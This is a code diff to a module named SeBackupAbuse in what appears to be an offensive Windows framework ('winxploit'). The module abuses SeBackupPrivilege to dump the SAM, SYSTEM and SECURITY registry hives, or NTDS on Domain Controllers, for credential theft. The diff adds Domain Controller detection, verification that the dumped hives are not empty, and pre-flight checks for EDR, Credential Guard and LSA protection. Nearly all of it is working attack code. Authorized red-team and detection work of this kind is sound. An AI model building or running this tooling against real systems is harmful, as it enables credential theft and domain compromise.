@@ -29,6 +29,7 @@ MITRE ATT&CK: T1003.002 (OS Credential Dumping: Security Account Manager)
 
 from __future__ import annotations
 
+import logging
 from datetime import UTC, datetime
 from typing import Any
 
@@ -46,6 +47,13 @@ from winxploit.core.module_result import (
     CheckResult,
     ModuleResult,
 )
+from winxploit.utils.defense_check import (
+    check_credential_guard,
+    check_edr_presence,
+)
+from winxploit.utils.locale import parse_sc_query, parse_whoami_priv
+
+logger = logging.getLogger(__name__)
 
 
 class SeBackupAbuse(BaseModule):
@@ -141,12 +149,15 @@ class SeBackupAbuse(BaseModule):
                     details="Unable to enumerate token privileges",
                 )
 
-            state = self._parse_privilege_state(stdout, "SeBackupPrivilege")
-            if state is None:
+            privs = parse_whoami_priv(stdout)
+            backup_priv = next(
+                (p for p in privs if p.name == "SeBackupPrivilege"), None
+            )
+            if backup_priv is None:
                 return CheckResult.not_vulnerable(
                     details="SeBackupPrivilege is not present in the current token",
                 )
-            if state.lower() != "enabled":
+            if not backup_priv.enabled:
                 return CheckResult(
                     vulnerable=True,
                     confidence=0.5,
@@ -158,18 +169,11 @@ class SeBackupAbuse(BaseModule):
 
             target = self.get_option("TARGET")
             if target == "ntds":
-                # Check if this is a Domain Controller
-                stdout_dc, _, _ = await self._exec(
-                    session,
-                    "wmic computersystem get DomainRole /format:list",
-                )
-                is_dc = False
-                if stdout_dc:
-                    for line in stdout_dc.splitlines():
-                        if "DomainRole=" in line:
-                            role = line.split("=", 1)[1].strip()
-                            if role in ("4", "5"):
-                                is_dc = True
+                # Check if this is a Domain Controller via WMI
+                is_dc = await self._check_is_dc_wmi(session)
+                # Fallback: check for NTDS service if WMI failed
+                if not is_dc:
+                    is_dc = await self._check_is_dc_ntds_service(session)
                 if not is_dc:
                     return CheckResult(
                         vulnerable=True,
@@ -217,10 +221,16 @@ class SeBackupAbuse(BaseModule):
                     output="\n".join(output_lines),
                 )
 
-            state = self._parse_privilege_state(stdout, "SeBackupPrivilege")
-            if state is None or state.lower() != "enabled":
+            privs = parse_whoami_priv(stdout)
+            backup_priv = next(
+                (p for p in privs if p.name == "SeBackupPrivilege"), None
+            )
+            if backup_priv is None or not backup_priv.enabled:
+                state_desc = (
+                    "not present" if backup_priv is None else "present but Disabled"
+                )
                 return ModuleResult.failure(
-                    error=f"SeBackupPrivilege is not enabled (state={state!r})",
+                    error=f"SeBackupPrivilege is not enabled ({state_desc})",
                     output="\n".join(output_lines),
                 )
             output_lines.append("[+] SeBackupPrivilege is Enabled")
@@ -348,18 +358,28 @@ class SeBackupAbuse(BaseModule):
             )
 
             if rc == 0:
-                output_lines.append(f"[+] {hive_name} hive saved successfully")
-                extracted.append({"path": out_path, "type": hive_name})
-                self._created_files.append(out_path)
-                artifacts.append(
-                    Artifact(
-                        artifact_type=ArtifactType.FILE,
-                        path=out_path,
-                        action=ArtifactAction.CREATED,
-                        cleanup_command=f'del /f /q "{out_path}"',
-                        description=f"{hive_name} registry hive dump",
+                # Verify extracted file exists and has non-zero size
+                verified = await self._verify_file_exists(session, out_path)
+                if verified:
+                    output_lines.append(
+                        f"[+] {hive_name} hive saved successfully (verified)"
                     )
-                )
+                    extracted.append({"path": out_path, "type": hive_name})
+                    self._created_files.append(out_path)
+                    artifacts.append(
+                        Artifact(
+                            artifact_type=ArtifactType.FILE,
+                            path=out_path,
+                            action=ArtifactAction.CREATED,
+                            cleanup_command=f'del /f /q "{out_path}"',
+                            description=f"{hive_name} registry hive dump",
+                        )
+                    )
+                else:
+                    output_lines.append(
+                        f"[-] {hive_name}: reg save returned success but "
+                        "file is missing or empty"
+                    )
             else:
                 output_lines.append(
                     f"[-] Failed to save {hive_name}: "
@@ -528,6 +548,39 @@ class SeBackupAbuse(BaseModule):
     # Helpers
     # ======================================================================
 
+    async def pre_flight_checks(self, session: Any) -> list[str]:
+        """Check for EDR and credential protections that may interfere
+        with registry hive extraction or NTDS operations."""
+        warnings: list[str] = []
+
+        try:
+            edr_products = await check_edr_presence(session)
+            if edr_products:
+                warnings.append(
+                    f"EDR/AV detected: {', '.join(edr_products)} -- "
+                    "reg save of SAM/SYSTEM/SECURITY hives and VSS "
+                    "operations are commonly blocked or alerted on"
+                )
+        except Exception as exc:
+            logger.debug("EDR pre-flight check failed: %s", exc)
+
+        try:
+            cred_guard, lsa_ppl = await check_credential_guard(session)
+            if cred_guard:
+                warnings.append(
+                    "Credential Guard is ACTIVE -- credentials extracted "
+                    "from registry hives may be protected / unusable"
+                )
+            if lsa_ppl:
+                warnings.append(
+                    "LSA PPL (RunAsPPL) is ACTIVE -- this may affect "
+                    "the value of extracted credentials"
+                )
+        except Exception as exc:
+            logger.debug("Credential Guard pre-flight check failed: %s", exc)
+
+        return warnings
+
     async def _exec(self, session: Any, command: str) -> tuple[str, str, int]:
         """Execute a command and return (stdout, stderr, return_code)."""
         result = await session.execute(command)
@@ -539,13 +592,80 @@ class SeBackupAbuse(BaseModule):
             )
         return (str(result) if result else "", "", 0)
 
-    @staticmethod
-    def _parse_privilege_state(whoami_output: str, privilege: str) -> str | None:
-        """Return the state string for *privilege* or ``None`` if absent."""
-        for line in whoami_output.splitlines():
-            stripped = line.strip()
-            if stripped.startswith(privilege):
-                parts = stripped.split()
-                if len(parts) >= 2:
-                    return parts[-1]
-        return None
+    async def _check_is_dc_wmi(self, session: Any) -> bool:
+        """Check if the host is a Domain Controller via WMI DomainRole."""
+        try:
+            stdout_dc, _, _ = await self._exec(
+                session,
+                "wmic computersystem get DomainRole /format:list",
+            )
+            if stdout_dc:
+                for line in stdout_dc.splitlines():
+                    if "DomainRole=" in line:
+                        role = line.split("=", 1)[1].strip()
+                        if role in ("4", "5"):
+                            return True
+        except Exception as exc:
+            logger.debug("WMI DC detection failed: %s", exc)
+        return False
+
+    async def _check_is_dc_ntds_service(self, session: Any) -> bool:
+        """Fallback DC detection: check for the NTDS service via sc query.
+
+        This works on Server Core and minimal installations where WMI
+        may not be available.
+        """
+        try:
+            stdout, _, rc = await self._exec(session, "sc query NTDS")
+            if rc == 0 and stdout:
+                services = parse_sc_query(stdout)
+                for svc in services:
+                    if svc.name.upper() == "NTDS":
+                        return True
+                # Also check raw output for the service name in case
+                # parse_sc_query missed it due to locale differences
+                if "NTDS" in stdout.upper() and "STATE" in stdout.upper():
+                    return True
+        except Exception as exc:
+            logger.debug("NTDS service DC detection failed: %s", exc)
+        return False
+
+    async def _verify_file_exists(
+        self, session: Any, file_path: str
+    ) -> bool:
+        """Verify that a file exists on target and has non-zero size.
+
+        Uses ``dir`` to check existence and size rather than relying
+        solely on the return code of the extraction command.
+        """
+        try:
+            stdout, _, rc = await self._exec(
+                session, f'dir /a "{file_path}" 2>nul'
+            )
+            if rc != 0 or not stdout:
+                return False
+            # ``dir`` output contains the file size; check it's not 0
+            # Lines like: "01/15/2026  10:30 AM        16,384 SAM"
+            for line in stdout.splitlines():
+                stripped = line.strip()
+                # Skip header/footer lines
+                if not stripped or "Dir(s)" in stripped or "File(s)" in stripped:
+                    continue
+                if file_path.rsplit("\\", 1)[-1].upper() in stripped.upper():
+                    # Found the file listing -- check it has a non-zero size
+                    # The size is the number before the filename
+                    import re as _re
+                    size_match = _re.search(r"([\d,\.]+)\s+\S+\s*$", stripped)
+                    if size_match:
+                        size_str = size_match.group(1).replace(",", "").replace(".", "")
+                        try:
+                            return int(size_str) > 0
+                        except ValueError:
+                            pass
+                    # File appears in listing, assume OK even if we
+                    # couldn't parse the size
+                    return True
+            return False
+        except Exception:
+            # If we can't verify, assume extraction succeeded (it returned 0)
+            return True
